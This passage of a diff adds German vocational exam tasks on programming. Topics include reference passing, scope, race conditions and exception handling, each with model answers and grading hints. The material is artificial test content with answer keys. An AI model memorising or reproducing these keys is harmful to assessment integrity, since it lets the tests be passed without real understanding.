+          "loesung": [
+           "dynamisch",
+           "dynamisch typisiert"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "Statisch typisiert (Java, C#): Der Typ jeder Variablen steht beim Übersetzen fest.",
+       "Dynamisch typisiert (Python): Der Typ gehört zum Wert und wird erst zur Laufzeit geprüft."
+      ]
+     },
+     {
+      "nr": "da",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Nutzwert von Java für das Backend."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "",
+       "ergebnis": 4.4,
+       "toleranz": 0.01,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "Java: 0,40 · 4 + 0,25 · 5 + 0,20 · 4 + 0,15 · 5 = 1,60 + 1,25 + 0,80 + 0,75 = 4,40"
+      ],
+      "hinweise": [
+       {
+        "text": "Gewichte mal Punkte summiert",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "db",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Nutzwert von C#."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "",
+       "ergebnis": 4.25,
+       "toleranz": 0.01,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "C#: 0,40 · 5 + 0,25 · 4 + 0,20 · 4 + 0,15 · 3 = 2,00 + 1,00 + 0,80 + 0,45 = 4,25"
+      ],
+      "hinweise": [
+       {
+        "text": "Gewichte mal Punkte summiert",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "dc",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Nutzwert von Python."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "",
+       "ergebnis": 3.6,
+       "toleranz": 0.01,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "Python: 0,40 · 3 + 0,25 · 5 + 0,20 · 2 + 0,15 · 5 = 1,20 + 1,25 + 0,40 + 0,75 = 3,60"
+      ],
+      "hinweise": [
+       {
+        "text": "Gewichte mal Punkte summiert",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "begruenden",
+      "text": [
+       "Begründen Sie eine Empfehlung für das Backend."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Empfehlung: Java mit dem höchsten Nutzwert 4,40, C# liegt knapp dahinter."
+      ],
+      "hinweise": [
+       {
+        "text": "Java empfohlen",
+        "punkte": 1
+       },
+       {
+        "text": "höchster Nutzwert 4,40, C# knapp dahinter",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u179",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 179,
+   "firma": "Pflegedienst Auental mobil",
+   "ausgangssituation": [
+    "Der ambulante Pflegedienst Auental mobil plant die Touren seiner Pflegekräfte mit einer Java-Anwendung. Nach einer Änderung wundert sich ein Kollege über Werte, die sich unerwartet ändern oder gerade nicht ändern. Er hat das Verhalten in zwei Testprogrammen nachgestellt (Anlage 1). Die Klasse Patient hat nur das öffentliche Attribut name."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Testprogramme (Java)",
+     "zeilen": [
+      "// Teil 1",
+      "static void anpassen(int minuten, int[] zeiten, StringBuilder notiz, String status) {",
+      "  minuten = minuten + 10;",
+      "  zeiten[0] = zeiten[0] + 10;",
+      "  notiz.append(\"!\");",
+      "  status = status + \"?\";",
+      "  zeiten = new int[] {99, 99};",
+      "}",
+      "int a = 5; int[] f = {5, 6};",
+      "StringBuilder b = new StringBuilder(\"Hi\"); String t = \"Ho\";",
+      "anpassen(a, f, b, t);",
+      "System.out.println(a + \" \" + f[0] + \" \" + b + \" \" + t);",
+      "",
+      "// Teil 2",
+      "Patient p1 = new Patient(\"Ada\");",
+      "Patient p2 = p1;",
+      "p2.name = \"Bea\";",
+      "Patient p3 = new Patient(\"Bea\");",
+      "System.out.println(p1.name + \" \" + (p1 == p2) + \" \" + (p1 == p3) + \" \" + p1.name.equals(p3.name));"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Wert- und Referenzübergabe in der Tourenplanung",
+    "punkte": 25,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie die Ausgabe des ersten Teils."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "luecke",
+       "felder": [
+        {
+         "name": "a",
+         "art": "text",
+         "loesung": [
+          "5"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "f[0]",
+         "art": "text",
+         "loesung": [
+          "15"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "b",
+         "art": "text",
+         "loesung": [
+          "Hi!"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "t",
+         "art": "text",
+         "loesung": [
+          "Ho"
+         ],
+         "punkte": 1
+        }
+       ]
+      },
+      "loesung": [
+       "Ausgabe: 5 15 Hi! Ho"
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "begruenden",
+      "text": [
+       "Begründen Sie die Werte von f[0] und t."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "a bleibt 5: Java übergibt immer eine Kopie des Werts, die Änderung von minuten wirkt nur lokal.",
+       "f[0] wird 15: Kopiert wird nur die Referenz auf dasselbe Array, die Änderung des Elements wirkt auf das Original. Die Zuweisung zeiten = new int[] {99, 99} ändert nur die lokale Referenz.",
+       "b wird Hi!: StringBuilder ist veränderlich, append ändert das gemeinsame Objekt.",
+       "t bleibt Ho: String ist unveränderlich, status + \"?\" erzeugt ein neues Objekt, das nur der lokalen Variablen zugewiesen wird."
+      ],
+      "hinweise": [
+       {
+        "text": "f[0]: Kopie der Referenz auf dasselbe Array, Elementänderung wirkt auf das Original; neue Zuweisung nur lokal",
+        "punkte": 3
+       },
+       {
+        "text": "t: String unveränderlich, status + \"?\" erzeugt neues Objekt nur für die lokale Variable",
+        "punkte": 3
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie die Ausgabe des zweiten Teils."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "luecke",
+       "felder": [
+        {
+         "name": "p1.name",
+         "art": "text",
+         "loesung": [
+          "Bea"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "p1 == p2",
+         "art": "text",
+         "loesung": [
+          "true"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "p1 == p3",
+         "art": "text",
+         "loesung": [
+          "false"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "equals",
+         "art": "text",
+         "loesung": [
+          "true"
+         ],
+         "punkte": 1
+        }
+       ]
+      },
+      "loesung": [
+       "Ausgabe: Bea true false true",
+       "p2 = p1 kopiert die Referenz, beide Variablen zeigen auf dasselbe Objekt, deshalb ist auch p1.name Bea."
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie den Unterschied zwischen == und equals bei Objekten."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "p1 == p2 ist true, weil == bei Objekten die Identität (gleiche Referenz) vergleicht.",
+       "p1 == p3 ist false, weil p3 ein eigenes Objekt ist, auch wenn der Inhalt gleich ist.",
+       "equals vergleicht bei String den Inhalt, deshalb ist das Ergebnis true."
+      ],
+      "hinweise": [
+       {
+        "text": "== vergleicht die Identität (gleiche Referenz), p1 == p3 false",
+        "punkte": 2
+       },
+       {
+        "text": "equals vergleicht den Inhalt (bei String), deshalb true",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "ea",
+      "operator": "beschreiben",
+      "text": [
+       "In der Tourenplanung werden Patientenobjekte an mehrere Touren weitergegeben. Beschreiben Sie, wie unveränderliche Objekte (Immutability) unerwartete Änderungen verhindern."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Ohne Setter kann keine Tour den Zustand eines geteilten Objekts verändern.",
+       "Eine Änderung erzeugt ein neues Objekt, die anderen Touren behalten den alten Stand."
+      ],
+      "hinweise": [
+       {
+        "text": "ohne Setter kann keine Tour den Zustand eines geteilten Objekts ändern",
+        "punkte": 2
+       },
+       {
+        "text": "Änderung erzeugt neues Objekt, andere Touren behalten den alten Stand",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "eb",
+      "operator": "skizzieren",
+      "text": [
+       "Skizzieren Sie die Klasse Patient entsprechend."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "public final class Patient {",
+       "  private final String name;",
+       "  public Patient(String name) { this.name = Objects.requireNonNull(name); }",
+       "  public String getName() { return name; }",
+       "  public Patient mitName(String neu) { return new Patient(neu); }",
+       "}",
+       "In aktuellem Java lässt sich das kürzer als record Patient(String name) schreiben."
+      ],
+      "hinweise": [
+       {
+        "text": "Klasse final, Attribut private final",
+        "punkte": 2
+       },
+       {
+        "text": "nur Getter, Änderung liefert neues Objekt",
+        "punkte": 1
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u180",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 180,
+   "firma": "Eventagentur Brockmann",
+   "ausgangssituation": [
+    "Die Eventagentur Brockmann vergibt für Konzerte fortlaufende Ticketnummern. Ein Auszubildender hat in C# die Klasse und das Hauptprogramm in Anlage 1 geschrieben."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Klasse Ticket und Hauptprogramm (C#)",
+     "zeilen": [
+      "public class Ticket {",
+      "  private static int naechsteNr = 100;",
+      "  private readonly int nr;",
+      "  private int zaehler = 0;",
+      "  public Ticket() { nr = naechsteNr++; zaehler++; }",
+      "  public string Info() {",
+      "    int zaehler = 5;",
+      "    return nr + \"/\" + zaehler + \"/\" + this.zaehler;",
+      "  }",
+      "  public static int Naechste => naechsteNr;",
+      "}",
+      "",
+      "var a = new Ticket(); var b = new Ticket(); var c = new Ticket();",
+      "Console.WriteLine(a.Info());",
+      "Console.WriteLine(c.Info());",
+      "Console.WriteLine(Ticket.Naechste);",
+      "for (int i = 0; i < 3; i++) { int rest = 3 - i; }",
+      "Console.WriteLine(i + rest);"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Laufende Ticketnummern mit static und lokalen Variablen",
+    "punkte": 27,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "erlaeutern",
+      "text": [
+       "Die letzte Zeile lässt sich nicht übersetzen. Erläutern Sie den Grund mit dem Begriff Gültigkeitsbereich."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "i ist nur im Kopf und Rumpf der for-Schleife gültig, rest nur im Block der Schleife.",
+       "Außerhalb der Schleife sind beide Namen unbekannt, der Compiler meldet einen Fehler."
+      ],
+      "hinweise": [
+       {
+        "text": "i nur in Kopf und Rumpf der for-Schleife gültig, rest nur im Block",
+        "punkte": 2
+       },
+       {
+        "text": "außerhalb unbekannt, Compiler meldet Fehler",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "ergaenzen",
+      "text": [
+       "Entfernen Sie die letzte Zeile gedanklich. Ermitteln Sie die drei Ausgaben der übrigen Zeilen und ergänzen Sie die Tabelle."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Zeile",
+        "Ausgabe"
+       ],
+       "zeilen": [
+        [
+         "1",
+         {
+          "loesung": [
+           "100/5/1"
+          ],
+          "punkte": 2
+         }
+        ],
+        [
+         "2",
+         {
+          "loesung": [
+           "102/5/1"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "3",
+         {
+          "loesung": [
+           "103"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "Zeile 1: 100/5/1",
+       "Zeile 2: 102/5/1",
+       "Zeile 3: 103",
+       "Jedes Ticket erhält den aktuellen Wert von naechsteNr, danach wird der Wert erhöht.",
+       "In Info() verdeckt die lokale Variable zaehler das Attribut, nur this.zaehler greift auf das Attribut mit dem Wert 1 zu."
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie für naechsteNr, nr, das Attribut zaehler und die lokale Variable zaehler jeweils Gültigkeitsbereich und Lebensdauer."
+      ],
+      "punkte": 8,
+      "angaben": 3,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 9
+      },
+      "loesung": [
+       "naechsteNr: statisches Klassenattribut, in der ganzen Klasse gültig, existiert einmal für alle Objekte bis zum Programmende.",
+       "nr: Instanzattribut, gehört zu einem Objekt und lebt so lange wie dieses Objekt.",
+       "Attribut zaehler: ebenfalls Instanzattribut, jedes Ticket hat seinen eigenen Wert 1.",
+       "Lokale Variable zaehler: nur innerhalb von Info() gültig und nur während des Aufrufs vorhanden."
+      ],
+      "hinweise": [
+       {
+        "text": "naechsteNr: statisch, ganze Klasse, einmal für alle Objekte bis Programmende",
+        "punkte": 2
+       },
+       {
+        "text": "nr: Instanzattribut, lebt so lange wie das Objekt",
+        "punkte": 2
+       },
+       {
+        "text": "Attribut zaehler: Instanzattribut, je Ticket eigener Wert",
+        "punkte": 2
+       },
+       {
+        "text": "lokale Variable zaehler: nur in Info(), nur während des Aufrufs",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "begruenden",
+      "text": [
+       "Begründen Sie, warum die Namensgleichheit in Info() und der Instanzzähler ungünstig sind."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "Gleiche Namen für lokale Variable und Attribut machen den Code schwer lesbar und verleiten zu Fehlern.",
+       "Der Instanzzähler ist sinnlos, weil jedes Objekt nur einmal erzeugt wird."
+      ],
+      "hinweise": [
+       {
+        "text": "gleiche Namen schwer lesbar, verleiten zu Fehlern",
+        "punkte": 3
+       },
+       {
+        "text": "Instanzzähler sinnlos, jedes Objekt wird nur einmal erzeugt",
+        "punkte": 3
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie, wie der Zähler aller verkauften Tickets richtig umgesetzt wird und welches Problem entsteht, wenn mehrere Kassen gleichzeitig Tickets erzeugen."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "Die Zahl der verkauften Tickets ergibt sich aus naechsteNr − 100 oder einem eigenen statischen Zähler.",
+       "Bei mehreren Kassen ist naechsteNr++ nicht atomar, zwei Threads können dieselbe Nummer erhalten.",
+       "Abhilfe schafft Interlocked.Increment(ref naechsteNr) oder eine Nummernvergabe über eine Datenbanksequenz."
+      ],
+      "hinweise": [
+       {
+        "text": "Zahl aus naechsteNr − 100 oder eigener statischer Zähler",
+        "punkte": 2
+       },
+       {
+        "text": "naechsteNr++ nicht atomar, doppelte Nummern möglich",
+        "punkte": 2
+       },
+       {
+        "text": "Abhilfe Interlocked.Increment oder Datenbanksequenz",
+        "punkte": 2
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u181",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 181,
+   "firma": "Programmkino am Wehr",
+   "ausgangssituation": [
+    "Das Programmkino am Wehr verkauft Plätze über eine Webseite und an der Kasse. Beide nutzen dasselbe Java-Objekt der Klasse Vorstellung (Anlage 1). Für die Spätvorstellung ist nur noch ein Platz frei (frei = 1), trotzdem erhalten zwei Kunden eine Buchungsbestätigung.",
+    "Die Threads Web (W) und Kasse (K) laufen in dieser Reihenfolge: W-Z1, K-Z1, W-Z2, K-Z2, W-Z3, W-Z4, K-Z3, K-Z4, W-Z5, K-Z5. Für Z5 lesen beide Threads verkauft nacheinander, es gibt dort keine Überschneidung."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Klasse Vorstellung (Java)",
+     "zeilen": [
+      "class Vorstellung {",
+      "  private int frei = 1;",
+      "  private int verkauft = 0;",
+      "  boolean buche() {",
+      "    if (frei > 0) { // Z1",
+      "      int f = frei; // Z2",
+      "      f = f - 1; // Z3",
+      "      frei = f; // Z4",
+      "      verkauft = verkauft + 1; // Z5",
+      "      return true;",
+      "    }",
+      "    return false;",
+      "  }",
+      "}"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Überbuchung bei der Platzreservierung verhindern",
+    "punkte": 21,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie für den angegebenen Ablauf die Werte von frei und verkauft am Ende sowie die Rückgaben beider Aufrufe."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "luecke",
+       "felder": [
+        {
+         "name": "frei am Ende",
+         "art": "zahl",
+         "loesung": [
+          "0"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "verkauft am Ende",
+         "art": "zahl",
+         "loesung": [
+          "2"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "Rückgabe Web",
+         "art": "text",
+         "loesung": [
+          "true"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "Rückgabe Kasse",
+         "art": "text",
+         "loesung": [
+          "true"
+         ],
+         "punkte": 1
+        }
+       ]
+      },
+      "loesung": [
+       "W-Z1 und K-Z1: Beide prüfen frei > 0 mit frei = 1, beide Bedingungen sind wahr.",
+       "W-Z2 und K-Z2: Beide lesen f = 1.",
+       "W-Z3, W-Z4: Web schreibt frei = 0.",
+       "K-Z3, K-Z4: Kasse rechnet ebenfalls 1 − 1 und schreibt frei = 0.",
+       "Ergebnis: frei = 0, verkauft = 2, beide Aufrufe liefern true. Ein Platz wurde doppelt verkauft, außerdem ging eine Verringerung von frei verloren (Lost Update)."
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie den Begriff Race Condition an diesem Beispiel."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Eine Race Condition liegt vor, wenn das Ergebnis von der zufälligen Reihenfolge paralleler Zugriffe auf gemeinsame Daten abhängt.",
+       "Hier sind Prüfen und Ändern (Check-then-Act) nicht atomar."
+      ],
+      "hinweise": [
+       {
+        "text": "Ergebnis hängt von der zufälligen Reihenfolge paralleler Zugriffe auf gemeinsame Daten ab",
+        "punkte": 2
+       },
+       {
+        "text": "hier sind Prüfen und Ändern (Check-then-Act) nicht atomar",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "ca",
+      "operator": "korrigieren",
+      "text": [
+       "Korrigieren Sie die Methode buche() mit synchronized so, dass nie mehr Plätze verkauft werden als frei sind."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "synchronized boolean buche() { ... } macht Prüfen und Ändern zu einem kritischen Abschnitt, den nur ein Thread gleichzeitig betritt."
+      ],
+      "hinweise": [
+       {
+        "text": "synchronized an der Methode (oder synchronized-Block um Prüfen und Ändern)",
+        "punkte": 2
+       },
+       {
+        "text": "Prüfen und Ändern als ein kritischer Abschnitt, nur ein Thread gleichzeitig",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "cb",
+      "operator": "korrigieren",
+      "text": [
+       "Korrigieren Sie buche() als zweite Lösung mit AtomicInteger und compareAndSet."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 6
+      },
+      "loesung": [
+       "int alt;",
+       "do { alt = frei.get(); if (alt <= 0) return false; } while (!frei.compareAndSet(alt, alt - 1));",
+       "verkauft.incrementAndGet();",
+       "return true;",
+       "compareAndSet schreibt nur, wenn der Wert seit dem Lesen unverändert ist, sonst wird erneut gelesen."
+      ],
+      "hinweise": [
+       {
+        "text": "frei als AtomicInteger, Schleife mit compareAndSet(alt, alt − 1)",
+        "punkte": 2
+       },
+       {
+        "text": "bei alt <= 0 false, verkauft atomar erhöht",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie, warum die Korrektur im Java-Objekt nicht mehr reicht, wenn die Webseite auf mehreren Servern läuft."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Jeder Server hat sein eigenes Objekt im Arbeitsspeicher, synchronized wirkt nur innerhalb eines Prozesses.",
+       "Die gemeinsame Wahrheit liegt in der Datenbank, deshalb muss dort atomar gebucht werden."
+      ],
+      "hinweise": [
+       {
+        "text": "jeder Server hat sein eigenes Objekt, synchronized wirkt nur innerhalb eines Prozesses",
+        "punkte": 2
+       },
+       {
+        "text": "gemeinsame Wahrheit liegt in der Datenbank",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie eine Lösung über die Datenbank."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "UPDATE vorstellung SET frei = frei - 1 WHERE id = ? AND frei > 0",
+       "Ist die Zahl der geänderten Zeilen 1, war die Buchung erfolgreich, bei 0 war kein Platz mehr frei.",
+       "Alternativ sperrt eine Transaktion mit SELECT ... FOR UPDATE den Datensatz bis zum Abschluss."
+      ],
+      "hinweise": [
+       {
+        "text": "atomares UPDATE ... SET frei = frei − 1 WHERE id = ? AND frei > 0",
+        "punkte": 2
+       },
+       {
+        "text": "geänderte Zeilen 1 = gebucht, 0 = kein Platz (oder SELECT ... FOR UPDATE)",
+        "punkte": 2
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u182",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 182,
+   "firma": "Druckerei Gerlach",
+   "ausgangssituation": [
+    "Die Druckerei Gerlach liest Aufträge aus Textdateien ein, die Kunden hochladen. Jede Zeile enthält eine Auflage als ganze Zahl. Der bisherige Java-Code (Anlage 1) stürzt bei fehlerhaften Dateien ab und lässt die Datei geöffnet.",
+    "Um den Ablauf von try, catch und finally zu verstehen, testet das Team die Methode in Anlage 2."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Bisherige Methode (Java)",
+     "zeilen": [
+      "int summeAuflagen(String pfad) throws IOException {",
+      "  BufferedReader r = new BufferedReader(new FileReader(pfad));",
+      "  int summe = 0;",
+      "  String zeile;",
+      "  while ((zeile = r.readLine()) != null) summe += Integer.parseInt(zeile);",
+      "  r.close();",
+      "  return summe;",
+      "}"
+     ]
+    },
+    {
+     "nr": "2",
+     "art": "code",
+     "titel": "Testmethode (Java)",
+     "zeilen": [
+      "static int teste(String s) {",
+      "  try {",
+      "    System.out.println(\"A\");",
+      "    int x = Integer.parseInt(s);",
+      "    System.out.println(\"B\");",
+      "    return x;",
+      "  } catch (NumberFormatException e) {",
+      "    System.out.println(\"C\");",
+      "    return -1;",
+      "  } finally {",
+      "    System.out.println(\"D\");",
+      "  }",
+      "}",
+      "System.out.println(teste(\"42\") + teste(\"4x\"));"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Ausnahmebehandlung beim Einlesen von Druckaufträgen",
+    "punkte": 26,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "ergaenzen",
+      "text": [
+       "Ermitteln Sie die vollständige Ausgabe des Testaufrufs. Ergänzen Sie die Tabelle."
+      ],
+      "punkte": 7,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Zeile",
+        "Ausgabe"
+       ],
+       "zeilen": [
+        [
+         "1",
+         {
+          "loesung": [
+           "A"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "2",
+         {
+          "loesung": [
+           "B"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "3",
+         {
+          "loesung": [
+           "D"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "4",
+         {
+          "loesung": [
+           "A"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "5",
+         {
+          "loesung": [
+           "C"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "6",
+         {
+          "loesung": [
+           "D"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "7",
+         {
+          "loesung": [
+           "41"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "A, B, D, A, C, D, 41",
+       "teste(\"42\") gibt A und B aus, merkt sich den Rückgabewert 42 und führt vor dem Verlassen finally mit D aus.",
+       "teste(\"4x\") gibt A aus, parseInt wirft die Ausnahme, B wird übersprungen, catch gibt C aus und finally D.",
+       "Die Summe 42 + (−1) = 41 wird erst nach beiden Aufrufen ausgegeben."
+      ],
+      "anlagen": [
+       "2"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie, wann der finally-Block ausgeführt wird."
+      ],
+      "punkte": 2,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 3
+      },
+      "loesung": [
+       "Der finally-Block läuft immer, egal ob der try-Block normal, mit return oder mit einer Ausnahme endet."
+      ],
+      "hinweise": [
+       {
+        "text": "immer, egal ob try normal, mit return oder mit Ausnahme endet",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "2"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie summeAuflagen neu mit try-with-resources. Leere Zeilen sollen übersprungen werden, ungültige Zeilen sollen eine eigene Ausnahme AuftragsFehler mit Zeilennummer auslösen."
+      ],
+      "punkte": 8,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 20
+      },
+      "loesung": [
+       "int summeAuflagen(Path pfad) throws IOException, AuftragsFehler {",
+       "  int summe = 0;",
+       "  int nr = 0;",
+       "  try (BufferedReader r = Files.newBufferedReader(pfad, StandardCharsets.UTF_8)) {",
+       "    String zeile;",
+       "    while ((zeile = r.readLine()) != null) {",
+       "      nr++;",
+       "      if (zeile.isBlank()) continue;",
+       "      try {",
+       "        summe = Math.addExact(summe, Integer.parseInt(zeile.trim()));",
+       "      } catch (NumberFormatException | ArithmeticException e) {",
+       "        throw new AuftragsFehler(\"Zeile \" + nr + \" ungültig: \" + zeile, e);",
+       "      }",
+       "    }",
+       "  }",
+       "  return summe;",
+       "}",
+       "public class AuftragsFehler extends Exception {",
+       "  public AuftragsFehler(String text, Throwable ursache) { super(text, ursache); }",
+       "}",
+       "Die ursprüngliche Ausnahme wird als Ursache weitergegeben, damit die Fehlersuche möglich bleibt."
+      ],
+      "hinweise": [
+       {
+        "text": "try-with-resources schließt den Reader in jedem Fall",
+        "punkte": 2
+       },
+       {
+        "text": "Zeilen gezählt, leere Zeilen übersprungen",
+        "punkte": 2
+       },
+       {
+        "text": "NumberFormatException wird zu AuftragsFehler mit Zeilennummer und Ursache",
+        "punkte": 2
+       },
+       {
+        "text": "Klasse AuftragsFehler erbt von Exception",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "erlaeutern",
+      "text": [
+       "Unterscheiden Sie geprüfte und ungeprüfte Ausnahmen in Java."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Geprüfte Ausnahmen (Unterklassen von Exception, die nicht von RuntimeException erben) muss der Aufrufer fangen oder mit throws weitergeben, der Compiler prüft das.",
+       "Ungeprüfte Ausnahmen (Unterklassen von RuntimeException) stehen meist für Programmierfehler und müssen nicht angegeben werden."
+      ],
+      "hinweise": [
+       {
+        "text": "geprüft: erbt von Exception, nicht von RuntimeException, Aufrufer muss fangen oder mit throws weitergeben, Compiler prüft",
+        "punkte": 2
+       },
+       {
+        "text": "ungeprüft: RuntimeException, meist Programmierfehler, keine Angabe nötig",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "ea",
+      "operator": "begruenden",
+      "text": [
